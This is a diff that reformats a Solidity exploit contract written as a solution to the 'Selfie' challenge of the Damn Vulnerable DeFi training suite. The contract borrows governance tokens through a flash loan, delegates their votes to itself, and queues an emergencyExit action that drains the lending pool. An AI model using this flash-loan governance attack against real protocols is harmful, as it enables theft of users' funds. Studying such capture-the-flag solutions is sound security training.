@@ -83,9 +83,6 @@ contract SelfieChallenge is Test {
     }
 }
 
-
-
-
 contract SelfiePoolExploit is IERC3156FlashBorrower {
     DamnValuableVotes voteToken;
     SimpleGovernance governance;
@@ -101,36 +98,33 @@ contract SelfiePoolExploit is IERC3156FlashBorrower {
         recovery = _recovery;
         Owner = msg.sender;
     }
-    function execute() external  {
+
+    function execute() external {
         require(msg.sender == Owner, "Not owner");
         pool.flashLoan(this, address(voteToken), voteToken.balanceOf(address(pool)), bytes(""));
     }
- 
 
-    function onFlashLoan(
-        address initiator,
-        address token,
-        uint256 amount,
-        uint256 fee,
-        bytes calldata data
-    ) external override returns (bytes32) {
+    function onFlashLoan(address initiator, address token, uint256 amount, uint256 fee, bytes calldata data)
+        external
+        override
+        returns (bytes32)
+    {
         require(initiator == address(this), "Not initiator");
         require(token == address(voteToken), "Not token");
         // delegate votes to self
         voteToken.delegate(address(this));
-        
+
         // make governance action to call emergencyExit to Owner
         bytes memory actionData = abi.encodeWithSignature("emergencyExit(address)", recovery);
         actionId = governance.queueAction(address(pool), 0, actionData);
 
         // give back loan
-        DamnValuableVotes(token).approve(address(pool), amount+fee);
-        
+        DamnValuableVotes(token).approve(address(pool), amount + fee);
+
         return keccak256("ERC3156FlashBorrower.onFlashLoan");
     }
 
-    function executeAction( )external {
-
+    function executeAction() external {
         governance.executeAction(actionId);
     }
 }
